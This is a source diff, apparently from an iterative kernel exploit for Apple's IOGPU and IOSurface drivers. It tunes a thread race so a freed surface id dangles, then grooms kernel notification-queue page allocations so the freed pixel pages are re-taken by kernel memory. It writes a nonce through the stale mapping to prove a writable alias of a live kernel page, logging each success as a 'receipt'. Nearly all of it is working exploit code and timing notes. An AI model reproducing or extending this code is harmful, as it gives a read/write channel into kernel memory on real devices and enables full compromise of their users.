@@ -58,7 +58,7 @@
 #import <time.h>
 #import <unistd.h>
 
-#define P198_BUILD   @"p198-fieldreflect-v7-idslot"
+#define P198_BUILD   @"p198-fieldreflect-v8-racedurnq"
 #define P198_ATTEMPTS 3
 #define P198_SECONDS  10
 #define P198_RACERS    4
@@ -268,6 +268,12 @@ static void *p198_r2(void *u) {
         }
         if (sid) atomic_store(&s->hot_sid, sid);
         CFRelease(v);
+        /* v8: the DEAD-ID GAP WIDENER. Without this, R2's next create
+           immediately re-takes the freed id and the racer can never land
+           in the dangling-entry window. 2ms keeps ~12 racer lookups in
+           every gap (4 racers x ~3000/s x 2ms) while keeping the id
+           source flowing. */
+        usleep(2000);
     }
     if (d) CFRelease(d);
     return NULL;
@@ -308,28 +314,31 @@ static void *p198_r3(void *u) {
     return NULL;
 }
 
-/* v4: the NQ kernel-page churn — ported from p197's R3 (ABI proven by
-   p195 on this SKU). ONE persistent IOGPU connection, continuous
-   exact-one-16K-page notification-queue creates marked at +0x100 and
-   +0x800 (clear of the IODataQueue header). If a freed zombie PIXEL page
-   is re-taken by an NQ allocation, the stale mapping shows the 0xC980
-   marker — the KERNEL-PAGE REBIND receipt: the surface's userland mapping
-   aliases a live kernel data-queue page (read AND write channel into
-   kernel-shared memory). Capped at P198_NQ_MAX for the p197-v3
-   crash-safety law; the connection is closed by the tap. */
-struct p198_nq_shared { atomic_bool stop; p198_io_connect_t uc; _Atomic uint64_t made, fail, batches; };
+/* v8: the NQ kernel-page churn, RUNNING FROM S1 (the critical fix).
+   The syslog-era analysis: a capturable zombie (Z3) needs the freed
+   PIXEL pages re-taken by an allocation that does NOT re-take the id —
+   and during S1 the only competing allocations were R2's own creates
+   (which take the id too -> live recycle, the class we kept catching).
+   NQ data-queue pages are exactly the right competitor: kernel-side
+   16K pages that never touch the id registry.
+   ROTATION-HOLD design: two connections; when a batch completes, the
+   PREVIOUS batch's connection stays open (its 300 pages HELD and live)
+   while the new batch churns. The held batch gives the capture-time
+   nonce scan a live pool. Marks encode batch+seq so a rebind names its
+   tenant. r4 closes both connections on every exit path. */
+struct p198_nq_shared {
+    atomic_bool stop;
+    _Atomic uint64_t made, fail, batches;
+    /* held-batch bookkeeping (written by r4, read by the tap's nonce scan) */
+    _Atomic uint64_t heldBatch, heldLo, heldHi;
+    _Atomic int heldCount;
+    uint64_t heldMaps[P198_NQ_MAX];
+};
 static void *p198_r4(void *u) {
     struct p198_nq_shared *ns = (struct p198_nq_shared *)u;
-    if (!p198_getsvc || !p198_ioopen || !p198_call || !p198_ioclose) { ns->uc = 0; return NULL; }
-    /* v5: BOUNDED CYCLING. The v4 device law: the one-shot 300-cap was
-       exhausted inside round 0, leaving 11 of 12 rounds with NO NQ pressure.
-       Cycling keeps the crash-safety cap per batch (the p197 v3 law) while
-       restoring continuous competition: each batch opens a connection,
-       creates P198_NQ_MAX exact-page queues marked with batch+seq, then
-       CLOSES the connection (p195 teardown law: closing frees the batch)
-       and repeats — freed NQ pages + the zombie's freed pages all in the
-       pool, every round. Marks carry the batch id so a rebind names its
-       tenant batch. r4 closes its own connection on every exit path. */
+    if (!p198_getsvc || !p198_ioopen || !p198_call || !p198_ioclose) return NULL;
+    p198_io_connect_t heldUc = 0;
+    uint64_t gseq = 0;   /* global create counter (monotonic across batches) */
     while (!atomic_load(&ns->stop)) {
         p198_io_service_t svc = p198_getsvc(*p198_mainPort, p198_match("IOGPU"));
         p198_io_connect_t uc = 0;
@@ -340,31 +349,40 @@ static void *p198_r4(void *u) {
             continue;
         }
         p198_objrel(svc);
-        ns->uc = uc;
-        uint64_t batch = atomic_load(&ns->batches);
-        uint64_t seq = 0;
-        while (!atomic_load(&ns->stop) && seq < P198_NQ_MAX) {
+        uint64_t batchId = atomic_load(&ns->batches);
+        uint64_t bLo = gseq, local = 0;
+        uint64_t maps[P198_NQ_MAX];
+        while (!atomic_load(&ns->stop) && local < P198_NQ_MAX) {
             uint64_t in[2] = { 0x1fd, 0x1c };
             struct { uint64_t mem; uint32_t id; uint32_t pad; } out;
             size_t osz = sizeof out;
-            memset(&out, 0, sizeof out);
+            memset(&out,0, sizeof out);
             if (p198_call(uc, P198_SEL_NQ_CREATE, in, 2, NULL, 0, NULL, NULL, &out, &osz) != 0 || !out.mem) {
                 atomic_fetch_add(&ns->fail, 1);
                 usleep(2000);
                 continue;
             }
             volatile uint64_t *w = (volatile uint64_t *)(uintptr_t)out.mem;
-            uint64_t mark = P198_NQ_MARK_BASE | ((batch & 0xffffull) << 16) | (uint64_t)(seq & 0xffffull);
+            uint64_t mark = P198_NQ_MARK_BASE | ((batchId & 0xffffull) << 16) | (local & 0xffffull);
             w[0x100 / 8] = mark;
             w[0x800 / 8] = mark;
-            seq++;
+            maps[local] = out.mem;
+            local++; gseq++;
             atomic_fetch_add(&ns->made, 1);
         }
-        p198_ioclose(uc);
-        ns->uc = 0;
+        if (local == 0) { p198_ioclose(uc); break; }   /* stopped mid-open: nothing to hold */
+        /* rotate: drop the old held batch, promote this one */
+        if (heldUc) p198_ioclose(heldUc);
+        heldUc = uc;
+        atomic_store(&ns->heldBatch, batchId);
+        atomic_store(&ns->heldLo, bLo);
+        atomic_store(&ns->heldHi, gseq - 1);
+        atomic_store(&ns->heldCount, (int)local);
+        memcpy(ns->heldMaps, maps, local * sizeof maps[0]);
         atomic_fetch_add(&ns->batches, 1);
     }
-    if (ns->uc) { p198_ioclose(ns->uc); ns->uc = 0; }
+    if (heldUc) p198_ioclose(heldUc);
+    atomic_store(&ns->heldCount, 0);
     return NULL;
 }
 
@@ -454,6 +472,18 @@ static void *p198_r4(void *u) {
             L(@"CopyValue control: healthy surface creation FAILED — control inconclusive");
         }
     }
+
+    /* ---- v8: the NQ churn starts BEFORE S1 and runs the whole tap ----
+       (the critical fix: capturable zombies need kernel-page competition
+       DURING the race, not just after capture) */
+    struct p198_nq_shared ns;
+    memset(&ns, 0, sizeof ns);
+    atomic_store(&ns.stop, false);
+    pthread_t tnq;
+    pthread_attr_t na;
+    pthread_attr_init(&na);
+    pthread_attr_set_qos_class_np(&na, QOS_CLASS_USER_INITIATED, 0);
+    pthread_create(&tnq, &na, p198_r4, &ns);
 
     /* ---- S1: capture + discriminate (p194's race, up to P198_ATTEMPTS) ---- */
     void *zombie = NULL; uint32_t zsid = 0; void *zbase = NULL;
@@ -556,6 +586,53 @@ static void *p198_r4(void *u) {
             }
         }
         if (f2) CFRelease(f2);
+
+        /* v8: CAPTURE-TIME NQ-REBIND check + NONCE SCAN. The racer may
+           have caught the Z3 zombie directly (id dangles, pixel pages
+           re-taken by a live kernel NQ allocation). If so, write a nonce
+           through the stale surface mapping and scan the HELD batch's NQ
+           maps for it — TWO userland mappings of ONE kernel page, both
+           addresses logged, = the write-alias receipt. */
+        {
+            uint64_t c100 = 0, c800 = 0;
+            p198_rq((volatile uint64_t *)((uint8_t *)fb + 0x100), &c100);
+            p198_rq((volatile uint64_t *)((uint8_t *)fb + 0x800), &c800);
+            int isNq = ((c100 >> 48) == 0xC980) || ((c800 >> 48) == 0xC980);
+            if (isNq) {
+                uint64_t which = (c100 >> 48) == 0xC980 ? c100 : c800;
+                uint64_t batch = (which >> 16) & 0xffffull;
+                L([NSString stringWithFormat:@"=== NQ-REBIND AT CAPTURE: marker 0x%016llx (batch %llu, seq %llu) read through "
+                   @"the stale surface mapping — the freed pixel pages were re-taken by a KERNEL data-queue allocation. "
+                   @"Read channel into kernel-shared memory live.", (unsigned long long)which,
+                   (unsigned long long)batch, (unsigned long long)(which & 0xffffull)]);
+                /* nonce scan against the held batch (r4 keeps ~300 live maps) */
+                uint64_t nonce = 0x5EEDC1985EEDC198ull;
+                size_t noff = ((c100 >> 48) == 0xC980) ? 0x100 : 0x800;
+                volatile uint64_t *nw = (volatile uint64_t *)((uint8_t *)fb + noff);
+                *nw = nonce;
+                __sync_synchronize();
+                int hc = atomic_load(&ns.heldCount);
+                uint64_t hb = atomic_load(&ns.heldBatch);
+                int found = -1;
+                for (int i = 0; i < hc && i < P198_NQ_MAX; i++) {
+                    uint64_t q = 0;
+                    if (p198_rq((volatile uint64_t *)(uintptr_t)ns.heldMaps[i], &q) != 0) continue;
+                    if (q == nonce) { found = i; break; }
+                }
+                if (found >= 0) {
+                    L([NSString stringWithFormat:@"=== WRITE-ALIAS RECEIPT: nonce 0x%llx written through the surface mapping "
+                       @"(base %p +%zu) FOUND in held NQ map %p (batch %llu, map %d) — TWO userland mappings of ONE "
+                       @"kernel page. Write-through-stale-mapping into LIVE kernel-shared memory demonstrated.",
+                       (unsigned long long)nonce, fb, noff, (void *)(uintptr_t)ns.heldMaps[found],
+                       (unsigned long long)hb, found]);
+                } else {
+                    L([NSString stringWithFormat:@"nonce not found in held batch (batch=%llu held=%llu, %d maps) — the aliased "
+                       @"page's batch already rotated/freed; the marker read is still the rebind receipt, the alias "
+                       @"confirmation needs a held-batch hit (re-roll or lengthen the hold).",
+                       (unsigned long long)batch, (unsigned long long)hb, hc]);
+                }
+            }
+        }
         zombie = f; zsid = sid; zbase = fb;
         p198_reflect(zombie, &cap);
         L([@"  capture-time reflection: " stringByAppendingString:p198_field_line("capture", &cap)]);
@@ -592,11 +669,7 @@ static void *p198_r4(void *u) {
     pthread_attr_init(&ca2);
     pthread_attr_set_qos_class_np(&ca2, QOS_CLASS_USER_INITIATED, 0);
     pthread_create(&tch, &ca2, p198_r3, &cs);
-    struct p198_nq_shared ns;
-    atomic_store(&ns.stop, false);
-    ns.made = 0; ns.fail = 0; ns.uc = 0; ns.batches = 0;   /* v6: batches was uninitialized stack garbage (the '2881 batches at round 0' artifact) */
-    pthread_t tnq;
-    pthread_create(&tnq, &ca2, p198_r4, &ns);
+    /* (the NQ thread was already started before S1 — v8) */
     int receipt = 0, refillReceipt = 0, nqReceipt = 0;
     for (int r = 0; r < P198_ROUNDS && !receipt; r++) {
         int sockOK = 0;
@@ -684,8 +757,7 @@ static void *p198_r4(void *u) {
     atomic_store(&cs.stop, true);
     pthread_join(tch, NULL);
     atomic_store(&ns.stop, true);
-    pthread_join(tnq, NULL);
-    if (ns.uc) p198_ioclose(ns.uc);
+    pthread_join(tnq, NULL);   /* r4 closes its own connections */
 
     /* v7: POST-CHURN ID-SLOT DISCRIMINATOR — the decisive zombie test that
        does NOT depend on the freed memory being refilled. After all churn:
